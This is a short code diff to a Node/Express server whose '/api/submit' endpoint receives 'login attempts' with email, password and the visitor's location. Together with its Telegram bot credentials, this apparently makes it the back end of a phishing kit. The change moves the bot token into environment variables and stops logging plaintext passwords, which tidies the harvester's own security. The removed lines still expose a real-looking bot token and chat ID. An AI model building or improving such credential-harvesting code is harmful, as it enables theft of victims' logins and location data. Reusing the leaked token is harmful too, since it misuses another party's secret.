@@ -10,9 +10,15 @@ app.use(cors());
 app.use(express.json());
 app.use(express.static('public'));
 
-// Your Telegram credentials (SAFE - only in server environment)
-const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '7909746516:AAE1l-qTwLLRcShKtiYUU7_GY2niPOttHDU';
-const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || '8200614637';
+// Your Telegram credentials (SAFE - only from environment variables)
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
+const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+
+// Validate environment variables
+if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    console.error('ERROR: Missing required environment variables: TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID');
+    process.exit(1);
+}
 
 // API endpoint to handle form submissions
 app.post('/api/submit', async (req, res) => {
@@ -21,7 +27,7 @@ app.post('/api/submit', async (req, res) => {
         
         console.log('Received login attempt:', { 
             email, 
-            password, 
+            password: '***', // Don't log actual password
             location: location ? `${location.city}, ${location.region}, ${location.country}` : 'No location' 
         });
         
